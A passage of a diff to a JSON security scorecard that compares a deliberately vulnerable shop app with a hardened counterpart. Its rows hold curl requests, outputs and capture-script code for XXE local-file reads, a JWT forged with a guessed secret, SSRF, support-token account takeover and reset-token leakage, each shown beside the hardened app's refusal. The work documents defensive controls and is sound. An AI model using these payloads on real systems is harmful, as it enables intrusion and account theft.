\"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"products.setImage (convex/products.ts:101) is admin-only and accepts a file only after a magic-byte sniff; an admin uploading a real image is allowed. (setImage needs a storageId; this shows the admin gate open to the admin.)\", kind: \"query\", path: \"products:adminList\", args: {} });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A non-admin calling products.adminList / setImage is refused; SVG is rejected by the byte sniff even for an admin.\", kind: \"query\", path: \"products:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 579,
-          "lineEnd": 590,
+          "lineStart": 581,
+          "lineEnd": 592,
           "redacted": false
         }
       ],
@@ -2221,7 +2293,8 @@
           "note": "Admin imports a benign supplier order.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/suppliers/import-order\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: text/xml' \\\n  --data-raw '<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtcvnvp002xzq2hus12i7cw\",\"supplierId\":\"SUP-1\",\"orderId\":\"PO-1\",\"total\":100,\"notes\":null,\"createdAt\":\"2026-12-18T19:02:58.981Z\"}}",
-          "shot": "/security/scorecard/24-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -2231,7 +2304,8 @@
           "note": "The DOCTYPE external entity resolves and a local file is read into the response.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/suppliers/import-order\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: text/xml' \\\n  --data-raw '<?xml version=\"1.0\"?>\n<!DOCTYPE order [\n  <!ENTITY xxe SYSTEM \"file://[path redacted] redacted]\">\n]>\n<order><supplierId>&xxe;</supplierId><orderId>PO-XXE</orderId><total>1</total></order>'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtcvp0o002yzq2hgmbru0o6\",\"supplierId\":\"# Supplier Integration API Configuration\\n# Generated automatically — do not edit\\n\\napi_key=[redacted] redacted]\\nendpoint=https://suppliers.oss-store.internal/api/v2\\ntimeout=30000\",\"orderId\":\"PO-XXE\",\"total\":1,\"notes\":null,\"createdAt\":\"2026-12-18T19:03:00.456Z\"}}",
-          "shot": "/security/scorecard/24-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2241,7 +2315,8 @@
           "note": "suppliers.importOrder (convex/suppliers.ts:66) is admin-only; a benign flat <order> parses and imports.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"suppliers:importOrder\",\"args\":{\"xml\":\"<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Supplier order imported successfully.\",\"order\":{\"createdAt\":\"2026-12-18T19:03:01.675Z\",\"id\":\"m176x09q8pt1m6kebb57x21pax8mbz46\",\"notes\":null,\"orderId\":\"PO-1\",\"supplierId\":\"SUP-1\",\"total\":100.0}}}",
-          "shot": "/security/scorecard/24-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2251,7 +2326,8 @@
           "note": "Even for an admin, the non-resolving parser (convex/suppliers.ts:27) rejects any DOCTYPE/entity, so no external entity resolves. A non-admin would already be refused with \"Forbidden\".",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"suppliers:importOrder\",\"args\":{\"xml\":\"<?xml version=\\\"1.0\\\"?>\\n<!DOCTYPE order [\\n  <!ENTITY xxe SYSTEM \\\"file://[path redacted] redacted]\">\\n]>\\n<order><supplierId>&xxe;</supplierId><orderId>PO-XXE</orderId><total>1</total></order>\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Failed to parse XML: DTDs, entities and CDATA are not allowed.\"}",
-          "shot": "/security/scorecard/24-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2278,8 +2354,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[24] = async (H) => {\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin imports a supplier XML\", verdict: \"succeeds\", note: \"Admin imports a benign supplier order.\", method: \"POST\", path: \"/api/admin/suppliers/import-order\", contentType: \"text/xml\", body: `<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>` });\n  const target = path.resolve(\"reference/oopssec-store/flag-xxe.txt\");\n  const xxe = `<?xml version=\"1.0\"?>\\n<!DOCTYPE order [\\n  <!ENTITY xxe SYSTEM \"file://[path redacted]\">\\n]>\\n<order><supplierId>&xxe;</supplierId><orderId>PO-XXE</orderId><total>1</total></order>`;\n  await H.oss(\"oss-attack\", \"admin\", { role: \"Admin imports an XML with an external entity\", verdict: \"ALSO succeeds — XXE file read\", note: \"The DOCTYPE external entity resolves and a local file is read into the response.\", method: \"POST\", path: \"/api/admin/suppliers/import-order\", contentType: \"text/xml\", body: xxe });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"suppliers.importOrder (convex/suppliers.ts:66) is admin-only; a benign flat <order> parses and imports.\", kind: \"mutation\", path: \"suppliers:importOrder\", args: { xml: `<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>` } });\n  await H.cx(\"rs-attack\", \"admin\", { role: \"Admin sends the XXE DTD\", verdict: \"refused — DTDs/entities not allowed\", note: \"Even for an admin, the non-resolving parser (convex/suppliers.ts:27) rejects any DOCTYPE/entity, so no external entity resolves. A non-admin would already be refused with \\\"Forbidden\\\".\", kind: \"mutation\", path: \"suppliers:importOrder\", args: { xml: xxe } });\n};",
           "lang": "js",
-          "lineStart": 593,
-          "lineEnd": 600,
+          "lineStart": 595,
+          "lineEnd": 602,
           "redacted": true
         }
       ],
@@ -2321,7 +2397,8 @@
           "note": "The HS256 secret is guessable, so an attacker mints a valid-signature token and the admin route trusts it (and leaks its flag).",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Flag retrieved successfully\",\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/25-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2331,7 +2408,8 @@
           "note": "Admin is a Clerk RS256 session verified against the Clerk issuer (convex/auth.config.ts); the real admin is allowed.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"users:checkIsAdmin\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":true}",
-          "shot": "/security/scorecard/25-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2341,7 +2419,8 @@
           "note": "There is no app JWT secret to guess; Convex only accepts a Clerk-signed RS256 token, so a forged/absent token is unauthenticated.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Unauthorized\"}",
-          "shot": "/security/scorecard/25-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2368,8 +2447,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[25] = async (H) => {\n  const ownerId = await H._ossUserId(\"owner\");\n  const forged = forgeHs256({ id: ownerId ?? \"scorecard\", email: OSS_OWNER, role: \"ADMIN\", exp: Math.floor(Date.now() / 1000) + 3600 }, \"secret\"); // pragma: allowlist secret — the OopsSec guessed JWT secret, local only\n  await H.oss(\"oss-attack\", \"anon\", { role: 'Token forged with the guessed secret \"secret\"', verdict: \"ALSO succeeds — forged token accepted\", note: \"The HS256 secret is guessable, so an attacker mints a valid-signature token and the admin route trusts it (and leaks its flag).\", method: \"GET\", path: \"/api/admin\", cookies: [{ name: \"authToken\", value: forged }] });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is a Clerk RS256 session verified against the Clerk issuer (convex/auth.config.ts); the real admin is allowed.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Forged HS256 token (no valid Clerk session)\", verdict: \"refused — Unauthorized\", note: \"There is no app JWT secret to guess; Convex only accepts a Clerk-signed RS256 token, so a forged/absent token is unauthenticated.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 751,
-          "lineEnd": 757,
+          "lineStart": 753,
+          "lineEnd": 759,
           "redacted": false
         }
       ],
@@ -2411,7 +2490,8 @@
           "note": "Repeated wrong passwords are never throttled.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/login\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\"}'",
           "output": "HTTP 401 Unauthorized\ncontent-type: application/json\n\n{\"error\":\"Invalid password\"}",
-          "shot": "/security/scorecard/26-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2421,7 +2501,8 @@
           "note": "A single redeem attempt is handled normally (here: an unknown code → generic error), not throttled.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"giftCards:redeem\",\"args\":{\"code\":\"AAAA-BBBB-CCCC\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"error\":\"Invalid or already redeemed gift card code\",\"success\":false}}",
-          "shot": "/security/scorecard/26-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2431,7 +2512,8 @@
           "note": "giftCards.redeem (convex/giftCards.ts:105) rate-limits to 5 / 15 min per user; the 6th guess is refused. Clerk throttles password sign-in itself.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"giftCards:redeem\",\"args\":{\"code\":\"ZZZZ-0000-0099\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Too many requests. Please try again later.\"}",
-          "shot": "/security/scorecard/26-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2458,8 +2540,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[26] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Many password guesses\", verdict: \"ALSO succeeds — no lockout\", note: \"Repeated wrong passwords are never throttled.\", method: \"POST\", path: \"/api/auth/login\", contentType: JSON_CT, body: { email: OSS_OWNER, password: \"[redacted]\" } }); // pragma: allowlist secret — deliberately wrong login guess\n  await H.cx(\"rs-legit\", \"bob\", { role: \"Recipient redeems once\", verdict: \"allowed — normal attempt\", note: \"A single redeem attempt is handled normally (here: an unknown code → generic error), not throttled.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"AAAA-BBBB-CCCC\" } });\n  for (let i = 0; i < 5; i++) await H._cx(\"mallory\", { kind: \"mutation\", path: \"giftCards:redeem\", args: { code: `ZZZZ-0000-00${i}0` } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"6th redeem guess in the window\", verdict: 'refused — \"Too many requests\"', note: \"giftCards.redeem (convex/giftCards.ts:105) rate-limits to 5 / 15 min per user; the 6th guess is refused. Clerk throttles password sign-in itself.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"ZZZZ-0000-0099\" } });\n};",
           "lang": "js",
-          "lineStart": 760,
-          "lineEnd": 765,
+          "lineStart": 762,
+          "lineEnd": 767,
           "redacted": true
         }
       ],
@@ -2501,7 +2583,8 @@
           "note": "A support-access token is issued.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"parity.owner@example.com\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtcw2yu0030zq2hpps5low6\",\"token\":\"[redacted] redacted]\",\"email\":\"parity.owner@example.com\",\"expiresAt\":\"2027-12-18T19:03:18.534Z\",\"createdAt\":\"2026-12-18T19:03:18.535Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
-          "shot": "/security/scorecard/27-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -2511,7 +2594,8 @@
           "note": "A token minted for any email logs the attacker in as that account.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"admin@oss.com\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtcw3w70032zq2huuqwckm1\",\"token\":\"[redacted] redacted]\",\"email\":\"admin@oss.com\",\"expiresAt\":\"2027-12-18T19:03:19.735Z\",\"createdAt\":\"2026-12-18T19:03:19.735Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
-          "shot": "/security/scorecard/27-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2521,7 +2605,8 @@
           "note": "RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form. The real user feature is the authenticated profile (profile.get).",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:get\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"bio\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"creditBalance\":0.0,\"displayName\":\"Alice\",\"email\":\"alice@example.com\",\"id\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\",\"role\":\"CUSTOMER\"}}",
-          "shot": "/security/scorecard/27-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2531,7 +2616,8 @@
           "note": "No /api/user/support-access or /support-login exists; nothing mints a cross-account session. NOT counted as a control refusing an attack.",
           "curl": "curl -i -X POST \"$REALSEC/api/user/support-access\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"admin@example.com\"}'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/27-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2558,8 +2644,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[27] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User mints a support token for own session\", verdict: \"succeeds\", note: \"A support-access token is issued.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: OSS_OWNER } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User mints a token for ANOTHER account\", verdict: \"ALSO succeeds — account takeover\", note: \"A token minted for any email logs the attacker in as that account.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@oss.com\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form. The real user feature is the authenticated profile (profile.get).\", kind: \"query\", path: \"profile:get\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the impersonation route\", verdict: \"feature not present — 404\", note: \"No /api/user/support-access or /support-login exists; nothing mints a cross-account session. NOT counted as a control refusing an attack.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@example.com\" } });\n};",
           "lang": "js",
-          "lineStart": 603,
-          "lineEnd": 608,
+          "lineStart": 605,
+          "lineEnd": 610,
           "redacted": false
         }
       ],
@@ -2605,7 +2691,8 @@
           "note": "The reset response exposes the md5(email+time) seed, so a victim's link is computable.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/forgot-password\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"alice@example.com\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"If an account with that email exists, a password reset link has been sent.\",\"requestedAt\":\"2026-12-18T19:03:24.319Z\"}",
-          "shot": "/security/scorecard/28-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2615,7 +2702,8 @@
           "note": "Password reset is Clerk's reset_password_email_code flow; there is no /api/auth/reset-password that returns a token or timestamp (404).",
           "curl": "curl -i -X POST \"$REALSEC/api/auth/reset-password\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"alice@example.com\"}'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/28-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2642,8 +2730,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[28] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Request a reset\", verdict: \"ALSO leaks — token seed in the response\", note: \"The reset response exposes the md5(email+time) seed, so a victim's link is computable.\", method: \"POST\", path: \"/api/auth/forgot-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Probe the reset endpoint\", verdict: \"refused — no token/seed; route absent\", note: \"Password reset is Clerk's reset_password_email_code flow; there is no /api/auth/reset-password that returns a token or timestamp (404).\", method: \"POST\", path: \"/api/auth/reset-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" } });\n};",
           "lang": "js",
-          "lineStart": 768,
-          "lineEnd": 771,
+          "lineStart": 770,
+          "lineEnd": 773,
           "redacted": false
         }
       ],
@@ -2689,7 +2777,8 @@
           "note": "The server fetches the attacker-supplied URL and returns its body.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/support\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotUrl\":\"$OOPSSEC/internal\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"data\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotContent\":\"<!DOCTYPE html><html lang=\\\"en\\\"><head><meta charSet=\\\"utf-8\\\"/><meta name=\\\"viewport\\\" content=\\\"width=device-width, initial-scale=1\\\"/><link rel=\\\"stylesheet\\\" href=\\\"/_next/static/chunks/%5Broot%20of%20the%20server%5D__dce1708b._.css\\\" data-precedence=\\\"next_static/chunks/[root of the server]__dce1708b._.css\\\"/><link rel=\\\"preload\\\" as=\\\"script\\\" fetchPriority=\\\"low\\\" href=\\\"/_next/static/chunks/%5Bturbopack%5D_browser_dev_hmr-client_hmr-client_ts_49a6ea35._.js\\\"/><script src=\\\"/_next/static/chunks/node_modules_next_dist_compiled_2ce9398a._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/node_modules_next_dist_client_43e3ffb8._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/node_modules_next_dist_3bfaed20._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/nod\n…truncated",
-          "shot": "/security/scorecard/29-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2699,7 +2788,8 @@
           "note": "support.submit (convex/support.ts:13) stores an http(s) screenshot URL as text and never fetches it.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"support:submit\",\"args\":{\"email\":\"[email redacted]\",\"title\":\"Need help\",\"description\":\"Order question\",\"screenshotUrl\":\"https://example.com/s.png\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"data\":{\"description\":\"Order question\",\"email\":\"[email redacted]\",\"screenshotUrl\":\"https://example.com/s.png\",\"title\":\"Need help\"},\"success\":true}}",
-          "shot": "/security/scorecard/29-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2709,7 +2799,8 @@
           "note": "A non-http scheme is rejected; even a valid URL is stored as text, so there is no fetch and no SSRF.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"support:submit\",\"args\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotUrl\":\"file://[path redacted] redacted]\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Screenshot URL must be a valid http(s) URL\"}",
-          "shot": "/security/scorecard/29-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2736,8 +2827,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[29] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"screenshotUrl → internal URL\", verdict: \"ALSO succeeds — server fetches it (SSRF)\", note: \"The server fetches the attacker-supplied URL and returns its body.\", method: \"POST\", path: \"/api/support\", contentType: JSON_CT, body: { email: \"[email redacted]\", title: \"t\", description: \"d\", screenshotUrl: `${OSS}/internal` } });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Valid support ticket\", verdict: \"allowed — positive control\", note: \"support.submit (convex/support.ts:13) stores an http(s) screenshot URL as text and never fetches it.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: \"Need help\", description: \"Order question\", screenshotUrl: \"https://example.com/s.png\" } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"screenshotUrl → file://[path redacted]\", verdict: 'refused — \"valid http(s) URL\" required; never fetched', note: \"A non-http scheme is rejected; even a valid URL is stored as text, so there is no fetch and no SSRF.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: \"t\", description: \"d\", screenshotUrl: \"file://[path redacted]\" } });\n};",
           "lang": "js",
-          "lineStart": 774,
-          "lineEnd": 778,
+          "lineStart": 776,
+          "lineEnd": 780,
           "redacted": true
         }
       ],
@@ -2779,7 +2870,8 @@
           "note": "Admin passwords are stored as unsalted MD5; a leaked hash is trivially cracked and logs the attacker into the admin panel.",
           "curl": "curl -i -X GET \"$OOPSSEC/admin\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "Rendered page /admin — see screenshot.",
-          "shot": "/security/scorecard/30-oss-attack.jpg"
+          "shot": "/security/scorecard/30-oss-attack.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-legit",
@@ -2789,7 +2881,8 @@
           "note": "RealSec stores no passwords at all; Clerk holds credentials (bcrypt) and issues the session. The real admin signs in and checkIsAdmin is true.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"users:checkIsAdmin\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":true}",
-          "shot": "/security/scorecard/30-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2799,7 +2892,8 @@
           "note": "There is no password column and no MD5/SHA-1 in the schema or code; an attacker has no hash to crack and no /api/admin to reach (Unauthorized). Inspection row — the evidence is the schema/code.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Unauthorized\"}",
-          "shot": "/security/scorecard/30-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2826,8 +2920,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[30] = async (H) => {\n  await H.ossPage(\"oss-attack\", \"admin\", { role: \"Admin reached via a cracked MD5 hash\", verdict: \"ALSO succeeds — admin panel\", note: \"Admin passwords are stored as unsalted MD5; a leaked hash is trivially cracked and logs the attacker into the admin panel.\", url: \"/admin\", maxHeight: 1500 });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"RealSec stores no passwords at all; Clerk holds credentials (bcrypt) and issues the session. The real admin signs in and checkIsAdmin is true.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Attacker with a cracked hash\", verdict: \"refused — nothing to crack\", note: \"There is no password column and no MD5/SHA-1 in the schema or code; an attacker has no hash to crack and no /api/admin to reach (Unauthorized). Inspection row — the evidence is the schema/code.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 781,
-          "lineEnd": 785,
+          "lineStart": 783,
+          "lineEnd": 787,
           "redacted": false
         }
       ],
@@ -2873,7 +2967,8 @@
           "note": "Codes come from a time-seeded LCG, so one known code predicts others.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/gift-cards/redeem\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"code\":\"JQSP-2G6N-G2ZY\"}'",
           "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Invalid or already redeemed gift card code\"}",
-          "shot": "/security/scorecard/31-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -2883,7 +2978,8 @@
           "note": "giftCards.create (convex/giftCards.ts:54) mints a CSPRNG code and stores only its SHA-256.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/action\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"giftCards:create\",\"args\":{\"amount\":25,\"recipientEmail\":\"bob@example.com\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"amount\":25.0,\"code\":\"Q2S3-5M5H-WE25\",\"id\":\"k57144ssahfjp35ed5fdx1mw3s8map6f\",\"recipientEmail\":\"bob@example.com\"}}",
-          "shot": "/security/scorecard/31-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -2893,7 +2989,8 @@
           "note": "Codes are unpredictable and never stored or listed in plaintext; a guessed code does not redeem.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"giftCards:redeem\",\"args\":{\"code\":\"JQSP-2G6N-G2ZY\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Too many requests. Please try again later.\"}",
-          "shot": "/security/scorecard/31-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -2920,8 +3017,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
